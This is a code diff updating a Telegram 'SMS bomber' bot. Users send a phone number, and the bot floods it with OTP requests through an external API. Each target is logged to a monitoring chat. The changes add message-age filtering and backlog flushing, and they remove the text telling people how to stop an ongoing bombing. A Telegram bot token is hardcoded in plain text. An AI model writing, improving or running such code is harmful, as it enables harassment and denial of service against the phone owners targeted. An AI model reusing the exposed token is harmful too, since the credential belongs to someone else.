@@ -1,6 +1,8 @@
 const BOT_TOKEN = "8961124271:AAGwXdvNo6Hl3OtuxIoj3MSrxk5-X9EVvW4";
 const API_BASE = process.env.API_BASE || "https://bmbrbynaitik.pages.dev/api/test-num";
 const LOG_CHAT_ID = -1005680196134;
+const DROP_OLD_UPDATES_ON_START = true;
+const MAX_MSG_AGE_SEC = 60; // 60s se purane messages ignore
 
 const START_TEXT = `💀 ULTRA HIGH SPEED BOMBER 💀
 🚀 
@@ -18,14 +20,15 @@ const START_TEXT = `💀 ULTRA HIGH SPEED BOMBER 💀
 
 ⚠️ Warning: Extreme phone destruction!
 ★ All Credit to @ItsLrnt 
-to stop bombing hit /stop if still continues OTP coming contact @ItsLrnt
+
 To start bombing 
 /bomb your 10 digit number 
 Example /bomb 999999999`;
 
+const INSTANCE_ID = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 7)}`;
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const cooldown = new Map();
-const activeRuns = new Map(); // key: `${chatId}:${userId}` -> AbortController
+const activeRuns = new Map(); // key: `${chatId}:${userId}` -> { controller, runId }
 
 function escapeHtml(str) {
   return String(str ?? "")
@@ -75,43 +78,29 @@ function formatLiveMessage(state) {
   } = state;
 
   const lines = [`Started bombing on ${num}`];
-
-  if (firstRespLine) {
-    lines.push(firstRespLine);
-  }
-
-  if (total > 0) {
-    lines.push(`Progress: ${doneCount}/${total} (${phase})`);
-  }
+  if (firstRespLine) lines.push(firstRespLine);
+  if (total > 0) lines.push(`Progress: ${doneCount}/${total} (${phase})`);
 
   const okShown = successList.slice(-12);
   const failShown = failedList.slice(-10);
 
-  lines.push("");
-  lines.push(`✅ Success (${successList.length}):`);
-  if (okShown.length === 0) {
-    lines.push("• none yet");
-  } else {
+  lines.push("", `✅ Success (${successList.length}):`);
+  if (okShown.length === 0) lines.push("• none yet");
+  else {
     for (const item of okShown) lines.push(`• ${item}`);
-    if (successList.length > okShown.length) {
-      lines.push(`... +${successList.length - okShown.length} more`);
-    }
+    if (successList.length > okShown.length) lines.push(`... +${successList.length - okShown.length} more`);
   }
 
-  lines.push("");
-  lines.push(`❌ Failed (${failedList.length}):`);
-  if (failShown.length === 0) {
-    lines.push("• none yet");
-  } else {
+  lines.push("", `❌ Failed (${failedList.length}):`);
+  if (failShown.length === 0) lines.push("• none yet");
+  else {
     for (const item of failShown) lines.push(`• ${item}`);
-    if (failedList.length > failShown.length) {
-      lines.push(`... +${failedList.length - failShown.length} more`);
-    }
+    if (failedList.length > failShown.length) lines.push(`... +${failedList.length - failShown.length} more`);
   }
 
   if (summary) {
-    lines.push("");
     lines.push(
+      "",
       `Done in ${(summary.totalDurationMs / 1000).toFixed(1)}s | OK: ${summary.fulfilled} | Fail: ${summary.rejected}`
     );
   }
@@ -267,7 +256,14 @@ async function handleMessage(msg) {
   const username = msg.from?.username ? `@${msg.from.username}` : "no_username";
   const firstName = msg.from?.first_name || ".";
   const text = (msg.text || "").trim();
+  const msgDate = Number(msg.date || 0);
   if (!chatId || !text) return;
+
+  // Purane queued/replayed messages ignore karo
+  if (msgDate && Math.floor(Date.now() / 1000) - msgDate > MAX_MSG_AGE_SEC) {
+    console.log(`Ignored stale message ${msg.message_id} from ${userId}`);
+    return;
+  }
 
   const runKey = `${chatId}:${userId}`;
 
@@ -277,12 +273,12 @@ async function handleMessage(msg) {
   }
 
   if (text === "/stop" || text.startsWith("/stop ")) {
-    const controller = activeRuns.get(runKey);
-    if (!controller) {
+    const active = activeRuns.get(runKey);
+    if (!active) {
       await tg("sendMessage", { chat_id: chatId, text: "No active bomb running." });
       return;
     }
-    controller.abort();
+    active.controller.abort();
     activeRuns.delete(runKey);
     await tg("sendMessage", { chat_id: chatId, text: "Stopped bombing." });
     await notifyGroup(
@@ -327,9 +323,10 @@ async function handleMessage(msg) {
       `📣 Bomb Triggered\nUser: ${escapeHtml(firstName)} (${escapeHtml(username)}, ID: ${userLink})\nTarget: ${escapeHtml(rawNum)}\nChat ID: ${escapeHtml(chatId)}`
     );
 
+    const runId = `${Date.now()}-${Math.random().toString(36).slice(2, 6)}`;
     const controller = new AbortController();
     const timeoutId = setTimeout(() => controller.abort(), 180000);
-    activeRuns.set(runKey, controller);
+    activeRuns.set(runKey, { controller, runId });
 
     try {
       const state = await runBombStream(rawNum, chatId, messageId, controller.signal);
@@ -361,16 +358,38 @@ async function handleMessage(msg) {
       }
     } finally {
       clearTimeout(timeoutId);
-      if (activeRuns.get(runKey) === controller) {
+      if (activeRuns.get(runKey)?.runId === runId) {
         activeRuns.delete(runKey);
       }
     }
   }
 }
 
+async function flushOldUpdates() {
+  let offset = 0;
+  while (true) {
+    const data = await tg("getUpdates", { offset, timeout: 0, limit: 100 });
+    const list = Array.isArray(data?.result) ? data.result : [];
+    if (list.length === 0) break;
+    offset = list[list.length - 1].update_id + 1;
+    await tg("getUpdates", { offset, timeout: 0, limit: 1 }).catch(() => {});
+    console.log(`Dropped ${list.length} backlog updates up to offset ${offset}`);
+    if (list.length < 100) break;
+  }
+  return offset;
+}
+
 async function loop() {
   let offset = 0;
-  console.log("Bot polling started...");
+  console.log(`Bot polling started... instance=${INSTANCE_ID}`);
+  if (DROP_OLD_UPDATES_ON_START) {
+    try {
+      offset = await flushOldUpdates();
+    } catch (err) {
+      console.error("Backlog flush error:", err?.message || err);
+    }
+  }
+
   while (true) {
     try {
       const data = await tg("getUpdates", { offset, timeout: 25 });
